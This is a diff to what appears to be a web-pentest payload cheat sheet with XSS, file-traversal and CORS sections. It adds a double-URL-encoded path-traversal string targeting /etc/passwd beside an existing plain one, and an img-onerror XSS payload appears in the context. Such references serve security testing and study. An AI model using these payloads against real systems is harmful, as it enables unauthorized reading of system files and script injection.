@@ -3,7 +3,8 @@
 `<img src=1 onerror=alert(1)>`
 
 ## File Traversal
-`../../../etc/passwd`
+`../../../etc/passwd` <br>
+`..%252f..%252f..%252fetc/passwd`
 
 ## CORS
 **Exploit Server**
